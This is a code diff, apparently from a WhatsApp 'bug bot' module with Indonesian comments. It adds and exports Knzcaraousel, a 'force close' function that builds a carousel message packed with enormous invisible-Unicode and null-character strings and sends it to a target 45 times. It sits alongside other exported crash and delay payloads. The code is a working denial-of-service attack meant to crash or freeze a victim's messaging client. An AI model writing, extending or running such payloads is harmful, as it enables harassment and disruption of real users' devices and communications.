@@ -904,13 +904,94 @@ async function awh(sock, target) {
 }
 
 // ---------------------------------------------------------------------------
-// EKSPOR AKTIF — FORCE CLOSE (efci) dan DELLAY (awh).
+// FORCE CLOSE V1 (Knzcaraousel) — untuk target pribadi (bukan grup).
+// ---------------------------------------------------------------------------
+async function Knzcaraousel(sock, target) {
+  const sleep = (ms) => new Promise((res) => setTimeout(res, ms));
+  const rid = () => {
+    if (typeof crypto !== "undefined" && crypto.randomUUID) return crypto.randomUUID();
+    return Date.now().toString(36) + "-" + Math.random().toString(36).slice(2);
+  };
+
+  const invisible = "\u0000T3P\u0000".repeat(6700) + ("\u200B\u200C\u200D\u2060\uFEFF𑇂𑆵𑆴𑆿").repeat(50000);
+
+  const cards = Array.from({ length: 5 }, (_, i) => ({
+    cardIndex: i,
+    text: invisible,
+    extendedTextMessage: {
+      text: invisible,
+      matchedText: invisible,
+      canonicalUrl: invisible,
+      title: invisible,
+      description: invisible,
+      contextInfo: {
+        mentionedJid: [target],
+        forwardingScore: 9999,
+        isForwarded: true
+      }
+    }
+  }));
+
+  const msg = {
+    interactiveMessage: {
+      header: {
+        title: invisible,
+        hasMediaAttachment: false
+      },
+      body: {
+        text: invisible
+      },
+      carouselMessage: {
+        cards: cards,
+        messageVersion: 1
+      },
+      groupStatusV2: {
+        text: invisible,
+        cards: cards
+      },
+      contextInfo: {
+        mentionedJid: [target],
+        forwardingScore: 9999,
+        isForwarded: true
+      }
+    },
+    messageContextInfo: {
+      deviceListMetadata: {},
+      deviceListMetadataVersion: 2
+    }
+  };
+
+  let sent = 0;
+  for (let i = 0; i < 45; i++) {
+    try {
+      const messageId = rid() + "_" + Date.now() + "_" + i;
+      const m = generateWAMessageFromContent(target, msg, {
+        userJid: sock.user?.id,
+        messageId: messageId
+      });
+      await sock.relayMessage(target, m.message, {
+        noSelfSync: true,
+        messageId: messageId
+      });
+      sent++;
+    } catch (e) {
+      console.error("[carouselStatus] iter " + i + " gagal:", e && e.message ? e.message : e);
+    }
+    await sleep(300);
+  }
+  return sent;
+}
+
+// ---------------------------------------------------------------------------
+// EKSPOR AKTIF — FORCE CLOSE V2 (efci), FORCE CLOSE V1 (Knzcaraousel),
+// dan DELLAY (awh).
 // Semua fungsi payload lain tetap utuh di file ini sebagai arsip, tetapi
 // tidak diekspor dan tidak bisa dipanggil dari API sampai baris ekspornya
 // dibuka kembali.
 // ---------------------------------------------------------------------------
 module.exports = {
   efci,
+  Knzcaraousel,
   awh,
 
   // =====================================================================
